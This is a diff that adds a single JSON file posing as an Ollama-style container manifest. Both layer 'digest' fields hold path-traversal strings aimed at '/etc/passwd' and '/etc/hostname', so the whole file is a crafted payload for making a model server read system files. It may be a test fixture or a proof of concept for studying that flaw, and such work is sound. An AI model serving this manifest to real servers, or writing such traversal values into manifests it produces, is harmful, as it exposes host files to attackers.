@@ -1,0 +1,1 @@
+{"schemaVersion":2,"mediaType":"application/vnd.docker.distribution.manifest.v2+json","config":{},"layers":[{"mediaType":"application/vnd.ollama.image.template","digest":"../../../../../../etc/passwd","size":2000},{"mediaType":"application/vnd.ollama.image.system","digest":"../../../../../../etc/hostname","size":100}]}
